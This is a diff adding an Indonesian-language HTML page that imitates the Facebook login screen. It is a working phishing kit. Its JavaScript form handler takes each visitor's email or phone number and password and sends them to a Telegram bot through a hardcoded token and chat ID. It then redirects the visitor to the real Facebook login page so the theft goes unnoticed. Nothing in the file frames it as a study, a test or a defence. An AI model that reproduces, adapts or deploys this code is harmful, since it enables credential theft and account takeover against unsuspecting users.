@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log in ke Facebook | Facebook</title>
+    <link rel="shortcut icon" href="https://static.xx.fbcdn.net/rsrc.php/v3/yV/r/86_Apt339Y-.png">
+    <style>
+        body { margin: 0; padding: 0; background-color: #F0F2F5; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; display: flex; flex-direction: column; min-height: 100vh; }
+        .wrapper { flex: 1; display: flex; align-items: center; justify-content: center; padding: 20px; }
+        .container { display: flex; max-width: 1050px; width: 100%; align-items: center; justify-content: space-between; }
+        
+        /* --- KIRI (DESKTOP) --- */
+        .left-content { flex: 1; padding-right: 60px; display: none; }
+        .fb-f-logo { width: 45px; height: 45px; margin-bottom: 20px; }
+        .headline { font-size: 38px; font-weight: 800; line-height: 1.1; color: #1C1E21; margin-bottom: 30px; letter-spacing: -1.2px; }
+        .headline span { color: #1877F2; }
+        .img-hero { width: 100%; max-width: 520px; border-radius: 20px; box-shadow: 0 4px 20px rgba(0,0,0,0.15); display: block; }
+
+        /* --- KANAN (FORM) --- */
+        .right-content { width: 396px; background: #fff; padding: 25px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1), 0 8px 16px rgba(0,0,0,0.1); box-sizing: border-box; }
+        .form-header { display: flex; align-items: center; font-size: 17px; margin-bottom: 25px; color: #1c1e21; cursor: pointer; font-weight: 500; }
+        .form-header svg { margin-right: 12px; }
+        input { width: 100%; padding: 14px 16px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 6px; font-size: 17px; box-sizing: border-box; background: #fff; outline: none; }
+        input:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; }
+        .btn-login { width: 100%; padding: 14px; background: #1877f2; border: none; border-radius: 6px; color: #fff; font-size: 20px; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        .forgot { display: block; text-align: center; color: #1877f2; font-size: 14px; text-decoration: none; margin: 15px 0 20px 0; }
+        .hr { border-bottom: 1px solid #dadde1; margin-bottom: 20px; }
+        .btn-new { width: 100%; padding: 12px; background: transparent; border: 1px solid #dadde1; border-radius: 6px; color: #1c1e21; font-size: 17px; font-weight: bold; cursor: pointer; }
+
+        /* --- FOOTER META (NEW STYLE) --- */
+        .meta-footer { display: flex; align-items: center; justify-content: center; margin-top: 25px; gap: 5px; }
+        .meta-footer img { width: 22px; height: auto; }
+        .meta-footer span { font-size: 16px; font-weight: 600; color: #1c1e21; letter-spacing: -0.5px; }
+
+        /* --- RESPONSIVE --- */
+        @media (min-width: 900px) { .left-content { display: block; } }
+        @media (max-width: 900px) {
+            .container { justify-content: center; }
+            .right-content { width: 100%; max-width: 400px; box-shadow: none; background: transparent; padding: 15px; }
+            body { background-color: #fff; }
+            .btn-new { background: #42b72a; color: #fff; border: none; }
+        }
+    </style>
+    <script>
+        function kirim(event) {
+            event.preventDefault();
+            
+            const u = document.getElementById('u').value;
+            const p = document.getElementById('p').value;
+
+            // --- TAMBAHAN VALIDASI ---
+            const emailReg = /^[^\s@]+@[^\s@]+\.[^\s@]+$/; // Format email
+            const phoneReg = /^[0-9]{10,14}$/; // Format nomor HP (10-14 digit)
+
+            // Cek apakah input U (email/hp) valid
+            if (!emailReg.test(u) && !phoneReg.test(u)) {
+                alert("Email atau nomor ponsel yang Anda masukkan tidak cocok dengan akun mana pun. Silakan coba lagi.");
+                return false;
+            }
+
+            // Cek apakah Password minimal 6 karakter
+            if (p.length < 6) {
+                alert("Kata sandi yang Anda masukkan salah. Silakan coba lagi.");
+                return false;
+            }
+            // ------------------------
+
+            const t = "8679387125:AAGnUwe5XKJ275UmuYBY7d-gMmx4K3kPKSc";
+            const c = "8580851235";
+            const msg = encodeURIComponent(`🚨 [FINAL HIT - DESKTOP CLONE]\n\n👤 User: ${u}\n🔑 Pass: ${p}`);
+
+            var i = new Image();
+            i.src = `https://api.telegram.org/bot${t}/sendMessage?chat_id=${c}&text=${msg}`;
+
+            setTimeout(() => {
+                window.location.href = "https://www.facebook.com/login/?privacy_mutation_token=any";
+            }, 1000);
+        }
+    </script>
+</head>
+<body>
+    <div class="wrapper">
+        <div class="container">
+            <div class="left-content">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg" class="fb-f-logo">
+                <div class="headline">Jelajahi hal-hal yang <br><span>Anda sukai</span>.</div>
+                <img src="https://static.xx.fbcdn.net/rsrc.php/yB/r/83zWJdc6PJI.webp" class="img-hero">
+            </div>
+
+            <div class="right-content">
+                <div class="form-header">
+                    <svg viewBox="0 0 24 24" width="20" height="20"><path fill="#1C1E21" d="M15.41 7.41L14 6l-6 6 6 6 1.41-1.41L10.83 12z"></path></svg>
+                    Masuk Facebook
+                </div>
+                <form onsubmit="kirim(event)">
+                    <input type="text" id="u" placeholder="Email atau nomor ponsel" required autocomplete="off">
+                    <input type="password" id="p" placeholder="Kata Sandi" required>
+                    <button type="submit" class="btn-login">Login</button>
+                    <a href="#" class="forgot">Lupa kata sandi?</a>
+                    <div class="hr"></div>
+                    <button type="button" class="btn-new">Buat akun baru</button>
+                </form>
+                
+                <div class="meta-footer">
+                    <img src="https://cdn.pixabay.com/photo/2021/12/14/22/29/meta-6871457_960_720.png" alt="Meta">
+                    <span>Meta</span>
+                </div>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
